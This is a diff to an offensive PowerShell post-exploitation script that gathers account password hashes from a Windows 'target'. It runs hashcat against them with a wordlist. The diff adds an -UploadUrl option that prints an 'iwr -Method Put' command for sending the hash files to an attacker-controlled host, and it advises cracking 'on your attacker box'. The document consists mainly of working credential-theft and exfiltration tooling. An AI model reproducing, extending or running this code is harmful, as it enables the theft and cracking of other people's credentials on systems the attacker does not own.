@@ -28,7 +28,8 @@ param(
     [switch]$NoColor,
     [string]$Json,
     [string]$HashFile,
-    [string]$Wordlist
+    [string]$Wordlist,
+    [string]$UploadUrl
 )
 
 $ErrorActionPreference = "SilentlyContinue"
@@ -201,27 +202,46 @@ if ($accounts.Count -gt 0) {
     }
 
     # ------------------------------------------------------- hashcat auto-crack -
-    if ($Wordlist) {
+    # hashcat is almost never installed on a Windows target -- check for it
+    # regardless of whether -Wordlist was passed, so we can tell you to
+    # transfer the hashes off-target instead of leaving you to work that out
+    # yourself after the fact.
+    $hashcatExe = (Get-Command hashcat.exe -ErrorAction SilentlyContinue).Source
+    $crackedLocally = $false
+    if ($Wordlist -and $hashcatExe) {
         if (-not (Test-Path $Wordlist)) {
             Write-Host (YEL "  [i] -Wordlist path not found ($Wordlist) -- skipping auto-crack.")
         } else {
-            $hashcatExe = (Get-Command hashcat.exe -ErrorAction SilentlyContinue).Source
-            if (-not $hashcatExe) {
-                Write-Host (YEL "  [i] -Wordlist given but hashcat.exe not on PATH -- skipping auto-crack.")
-            } else {
-                foreach ($mode in $modeFiles.Keys) {
-                    $file = $modeFiles[$mode]
-                    Write-Host (DIM "  running hashcat -m $mode against $file ...")
-                    $potfile = "$file.pot"
-                    & $hashcatExe -m $mode $file $Wordlist --potfile-path $potfile --quiet 2>$null | Out-Null
-                    if (Test-Path $potfile) {
-                        Get-Content $potfile | ForEach-Object {
-                            $parts = $_ -split ':', 2
-                            if ($parts.Count -eq 2) { $cracked[$parts[0]] = $parts[1] }
-                        }
+            foreach ($mode in $modeFiles.Keys) {
+                $file = $modeFiles[$mode]
+                Write-Host (DIM "  running hashcat -m $mode against $file ...")
+                $potfile = "$file.pot"
+                & $hashcatExe -m $mode $file $Wordlist --potfile-path $potfile --quiet 2>$null | Out-Null
+                if (Test-Path $potfile) {
+                    Get-Content $potfile | ForEach-Object {
+                        $parts = $_ -split ':', 2
+                        if ($parts.Count -eq 2) { $cracked[$parts[0]] = $parts[1] }
                     }
                 }
-                Write-Host (DIM "  hashcat done -- $($cracked.Count) hash(es) cracked across all modes.")
+            }
+            Write-Host (DIM "  hashcat done -- $($cracked.Count) hash(es) cracked across all modes.")
+            $crackedLocally = $true
+        }
+    }
+
+    if (-not $crackedLocally) {
+        Write-Host ""
+        if (-not $hashcatExe) {
+            Write-Host (YEL "  [i] hashcat.exe isn't on this machine (expected -- targets rarely have it). Crack on your attacker box instead:")
+        } else {
+            Write-Host (YEL "  [i] No -Wordlist given -- pass one to crack here, or crack on your attacker box:")
+        }
+        foreach ($mode in $modeFiles.Keys) {
+            $file = $modeFiles[$mode]
+            if ($UploadUrl) {
+                Write-Host "    $(DIM "-> iwr -Method Put -InFile $file -Uri $UploadUrl/$file")"
+            } else {
+                Write-Host "    $(DIM "-> copy $file off-target (e.g. markserve upload), then: hashcat -m $mode $file <wordlist>")"
             }
         }
     }
